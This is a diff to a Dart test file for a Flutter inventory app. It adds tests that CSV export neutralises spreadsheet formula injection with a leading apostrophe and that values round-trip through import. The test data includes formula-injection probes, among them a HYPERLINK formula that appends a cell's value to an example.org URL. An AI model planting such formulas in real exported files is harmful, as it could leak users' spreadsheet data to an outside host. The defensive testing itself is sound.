@@ -1,3 +1,4 @@
+import 'package:csv/csv.dart';
 import 'package:flutter_test/flutter_test.dart';
 import 'package:preppsuite_flutter/features/inventory/application/inventory_csv_export.dart';
 import 'package:preppsuite_flutter/features/inventory/application/inventory_csv_import.dart';
@@ -84,6 +85,119 @@ void main() {
       final csv = buildInventoryCsv([]);
 
       expect(csv.trim().split('\r\n'), hasLength(1));
+    });
+  });
+
+  group('a cell a spreadsheet would calculate (#522)', () {
+    // What a spreadsheet reads: the cells, quotes taken off.
+    List<String> cells(InventoryItem row) => [
+      for (final cell in Csv(
+        fieldDelimiter: ';',
+      ).decode(buildInventoryCsv([row]).replaceFirst('\uFEFF', '')).last)
+        '$cell',
+    ];
+
+    test('goes out behind an apostrophe, in every column of text', () {
+      for (final start in ['=', '+', '-', '@', '\t', '\r']) {
+        final text = '${start}SUM(A1)';
+        expect(
+          cells(
+            item(
+              name: text,
+              category: text,
+              unit: text,
+              storageLocation: text,
+              notes: text,
+            ),
+          ),
+          [
+            "'$text",
+            "'$text",
+            '5',
+            "'$text",
+            "'$text",
+            '',
+            '',
+            "'$text",
+          ],
+          reason: 'beginning with ${start.codeUnits}',
+        );
+      }
+    });
+
+    test('numbers and dates stay what they are, and so does other text', () {
+      expect(
+        cells(
+          item(
+            name: 'Reis - parboiled',
+            quantity: -2,
+            minQuantity: 1.5,
+            expirationDate: DateTime(2027, 1, 5),
+            notes: 'a=b',
+          ),
+        ),
+        [
+          'Reis - parboiled',
+          'food',
+          '-2',
+          'Stk',
+          'Keller',
+          '2027-01-05',
+          '1.5',
+          'a=b',
+        ],
+      );
+    });
+
+    test('comes back exactly as it went out', () {
+      for (final text in [
+        '- für die Katze',
+        '=HYPERLINK("https://example.org/?x="&A1;"Reis")',
+        '+49 30 1234567',
+        '@home',
+        '-5',
+        '-',
+        // An apostrophe of its own, in front of an ordinary name and in
+        // front of what looks like a formula.
+        "'s Hertogenbosch",
+        "''doppelt''",
+        "'",
+        "'=x",
+        "''-x",
+        "'@",
+        'Zeile eins\n=Zeile zwei',
+      ]) {
+        final row = parseInventoryCsv(
+          buildInventoryCsv([
+            item(name: text, unit: text, storageLocation: text, notes: text),
+          ]),
+        ).rows.single;
+        final parsed = row.parsed!;
+        expect(
+          [parsed.name, parsed.unit, parsed.storageLocation, parsed.notes],
+          everyElement(text),
+        );
+        // What the dialog for repairing a row starts from.
+        expect([row.nameRaw, row.notesRaw], everyElement(text));
+      }
+    });
+
+    test('white space in front is dropped by the import, as before', () {
+      final parsed = parseInventoryCsv(
+        buildInventoryCsv([item(name: '\tReis', notes: '\r=x')]),
+      ).rows.single.parsed!;
+      expect(parsed.name, 'Reis');
+      expect(parsed.notes, '=x');
+    });
+
+    test('an export of an earlier version reads as it always did', () {
+      final parsed = parseInventoryCsv(
+        'name;category;quantity;unit;storageLocation;notes\n'
+        "=1+1;food;2;Stk;'t Kelder;- für die Katze\n",
+      ).rows.single.parsed!;
+      expect(parsed.name, '=1+1');
+      expect(parsed.storageLocation, "'t Kelder");
+      expect(parsed.notes, '- für die Katze');
     });
   });
 
